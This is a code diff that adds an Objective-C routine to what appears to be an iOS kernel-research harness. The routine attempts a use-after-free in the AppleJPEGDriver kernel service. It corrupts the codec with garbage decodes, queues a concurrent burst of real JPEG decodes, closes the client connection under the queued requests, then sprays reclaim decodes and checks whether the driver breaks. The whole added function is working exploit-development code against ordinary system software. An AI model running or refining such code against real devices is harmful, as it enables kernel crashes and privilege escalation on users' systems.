@@ -2477,6 +2477,173 @@ NSString *ModJPEGUAF3(void) {
     return out;
 }
 
+// ---- the one combination not yet tried -------------------------------------
+// Round 3 disproved the codec-breaker hypothesis as it was built: both the
+// clean driver and the broken-codec variant answered identically
+// (errs=32, max=3-5 ms).  But the burst used the GARBAGE source, which the
+// driver rejects instantly with 0xe00002d1 - so nothing ever queued behind
+// anything.  The stall hunt's 120 s hang used the REAL 2048x2048 JPEG.
+//
+// So the untried combination is: break a codec with garbage decodes on a
+// separate connection, THEN fire the concurrent burst at the REAL JPEG source,
+// so the requests queue behind a codec that cannot finish them.
+NSString *ModJPEGUAF4(void) {
+    NSMutableString *out = [NSMutableString string];
+    [@"" writeToFile:jpegUAFFile() atomically:YES
+             encoding:NSUTF8StringEncoding error:nil];
+
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceNameMatching("AppleJPEGDriver"));
+    if (!svc) svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceMatching("AppleJPEGDriver"));
+    if (!svc) { [out appendString:@"AppleJPEGDriver: service not found\n"]; return out; }
+
+    const uint32_t W = 2048, H = 2048;
+    UIGraphicsBeginImageContext(CGSizeMake(W, H));
+    [[UIColor redColor] setFill];
+    UIRectFill(CGRectMake(0, 0, W, H));
+    UIImage *im = UIGraphicsGetImageFromCurrentImageContext();
+    UIGraphicsEndImageContext();
+    NSData *jpeg = UIImageJPEGRepresentation(im, 0.9);
+    if (!jpeg) { [out appendString:@"JPEG generation failed\n"]; IOObjectRelease(svc); return out; }
+
+    IOSurfaceRef rsrc = jpegMakeSrc(jpeg);      // the REAL JPEG
+    IOSurfaceRef dst  = jpegMakeDst(W, H);
+    size_t n = (jpeg.length + 0x3FFF) & ~0x3FFFUL;
+    NSDictionary *gprops = @{
+        (id)kIOSurfaceWidth: @(n), (id)kIOSurfaceHeight: @1,
+        (id)kIOSurfaceBytesPerElement: @1, (id)kIOSurfacePixelFormat: @0x20202020};
+    IOSurfaceRef gsrc = IOSurfaceCreate((__bridge CFDictionaryRef)gprops);
+    if (!rsrc || !dst || !gsrc) {
+        [out appendString:@"surface creation failed\n"];
+        if (rsrc) CFRelease(rsrc);
+        if (dst) CFRelease(dst);
+        if (gsrc) CFRelease(gsrc);
+        IOObjectRelease(svc);
+        return out;
+    }
+    IOSurfaceLock(gsrc, 0, NULL);
+    memset(IOSurfaceGetBaseAddress(gsrc), 0x41, jpeg.length);
+    IOSurfaceUnlock(gsrc, 0, NULL);
+    uint32_t rID = IOSurfaceGetID(rsrc), gID = IOSurfaceGetID(gsrc);
+    uint32_t dID = IOSurfaceGetID(dst);
+    NSString *hdr = [NSString stringWithFormat:@"rsrc=%u gsrc=%u dst=%u jpeg=%lu B",
+                     rID, gID, dID, (unsigned long)jpeg.length];
+    jpegUAFFlog(hdr); [out appendFormat:@"%@\n", hdr];
+
+    const int NT = 8, NI = 4;
+
+    for (int variant = 0; variant < 2; variant++) {
+        BOOL breaker = (variant == 1);
+        NSString *vl = [NSString stringWithFormat:@"--- variant %d (%@) ---",
+                        variant, breaker ? @"codec broken, burst at REAL jpeg"
+                                        : @"clean driver, burst at REAL jpeg"];
+        jpegUAFFlog(vl); [out appendFormat:@"%@\n", vl];
+
+        if (breaker) {
+            for (int k = 0; k < 4; k++) {
+                io_connect_t bc = 0;
+                if (IOServiceOpen(svc, mach_task_self(), 0, &bc) != KERN_SUCCESS || !bc) continue;
+                JPEGIOStruct in, o; memset(&in, 0, sizeof in);
+                in.sourceID = gID; in.destID = dID;
+                in.width = W; in.height = H; in.outWidth = W; in.outHeight = H;
+                in.subsampling = 3; in.inSize = (uint32_t)jpeg.length;
+                in.outSize = W * H * 4;
+                size_t os = sizeof o;
+                kern_return_t kr = IOConnectCallStructMethod(bc, 1, &in,
+                    sizeof in, &o, &os);
+                jpegUAFFlog([NSString stringWithFormat:@"breaker %d: kr=%#x", k, kr]);
+                IOServiceClose(bc);
+            }
+            usleep(500000);
+        }
+
+        io_connect_t victim = 0;
+        if (IOServiceOpen(svc, mach_task_self(), 0, &victim) != KERN_SUCCESS || !victim) {
+            jpegUAFFlog(@"victim open failed"); continue;
+        }
+        __block int okc = 0, errc = 0, otherc = 0;
+        __block uint64_t maxms = 0;
+        dispatch_group_t g = dispatch_group_create();
+        for (int t = 0; t < NT; t++) {
+            dispatch_group_async(g,
+                dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+                for (int i = 0; i < NI; i++) {
+                    JPEGIOStruct in, o; memset(&in, 0, sizeof in);
+                    in.sourceID = rID; in.destID = dID;   // the REAL JPEG
+                    in.width = W; in.height = H;
+                    in.outWidth = W; in.outHeight = H;
+                    in.subsampling = 3; in.inSize = (uint32_t)jpeg.length;
+                    in.outSize = W * H * 4;
+                    size_t os = sizeof o;
+                    uint64_t t0 = clock_gettime_nsec_np(CLOCK_MONOTONIC);
+                    kern_return_t kr = IOConnectCallStructMethod(victim, 1,
+                        &in, sizeof in, &o, &os);
+                    uint64_t dt = (clock_gettime_nsec_np(CLOCK_MONOTONIC) - t0)
+                                  / 1000000ULL;
+                    if (kr == KERN_SUCCESS) __sync_fetch_and_add(&okc, 1);
+                    else if (kr == 0xe00002c2 || kr == 0xe00002d1 ||
+                             kr == 0xe00002bc) __sync_fetch_and_add(&errc, 1);
+                    else __sync_fetch_and_add(&otherc, 1);
+                    if (dt > maxms) __sync_fetch_and_add(&maxms, dt);
+                }
+            });
+        }
+        usleep(6000000);
+        NSString *ql = [NSString stringWithFormat:
+            @"queued so far: ok=%d errs=%d other=%d max=%llu ms",
+            okc, errc, otherc, (unsigned long long)maxms];
+        jpegUAFFlog(ql); [out appendFormat:@"%@\n", ql];
+
+        IOServiceClose(victim);
+        jpegUAFFlog(@"victim closed under the queued requests");
+        usleep(500000);
+
+        int reclaimed = 0;
+        for (int k = 0; k < 20; k++) {
+            io_connect_t rc = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &rc) != KERN_SUCCESS || !rc) continue;
+            for (int j = 0; j < 5; j++) {
+                if (jpegAsyncDecode(rc, rID, dID, W, H, 0x7C00 + j) == KERN_SUCCESS)
+                    reclaimed++;
+            }
+            IOServiceClose(rc);
+        }
+        NSString *rl = [NSString stringWithFormat:@"reclaimed=%d", reclaimed];
+        jpegUAFFlog(rl); [out appendFormat:@"%@\n", rl];
+
+        for (int k = 0; k < 4; k++) {
+            io_connect_t fc = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &fc) != KERN_SUCCESS || !fc) continue;
+            JPEGIOStruct in, o; memset(&in, 0, sizeof in);
+            in.sourceID = rID; in.destID = dID;
+            in.width = 64; in.height = 64; in.outWidth = 64; in.outHeight = 64;
+            in.subsampling = 3; in.inSize = 913; in.outSize = 64 * 64 * 4;
+            size_t os = sizeof o;
+            kern_return_t kr = IOConnectCallStructMethod(fc, 1, &in, sizeof in, &o, &os);
+            jpegUAFFlog([NSString stringWithFormat:@"force HW: kr=%#x", kr]);
+            IOServiceClose(fc);
+        }
+
+        dispatch_group_wait(g, dispatch_time(DISPATCH_TIME_NOW, 25 * NSEC_PER_SEC));
+        NSString *fl = [NSString stringWithFormat:
+            @"final: ok=%d errs=%d other=%d max=%llu ms",
+            okc, errc, otherc, (unsigned long long)maxms];
+        jpegUAFFlog(fl); [out appendFormat:@"%@\n", fl];
+        BOOL healthy = jpegHealth(svc);
+        jpegUAFFlog([NSString stringWithFormat:@"driver %@",
+                     healthy ? @"OK" : @"BROKEN"]);
+        [out appendFormat:@"driver %@\n", healthy ? @"OK" : @"BROKEN"];
+        if (!healthy) break;
+    }
+
+    IOObjectRelease(svc);
+    CFRelease(rsrc); CFRelease(gsrc); CFRelease(dst);
+    NSString *fin = [NSString stringWithFormat:@"uaf4 done, log: %@", jpegUAFFile()];
+    jpegUAFFlog(fin); [out appendFormat:@"%@\n", fin];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -2530,6 +2697,7 @@ NSString *RunKernelPath(NSString *name) {
     // third prefix collision of the same kind found in this dispatcher.
     if ([name hasPrefix:@"jpeg uaf2"])          return ModJPEGUAF2();
     if ([name hasPrefix:@"jpeg uaf3"])          return ModJPEGUAF3();
+    if ([name hasPrefix:@"jpeg uaf4"])          return ModJPEGUAF4();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
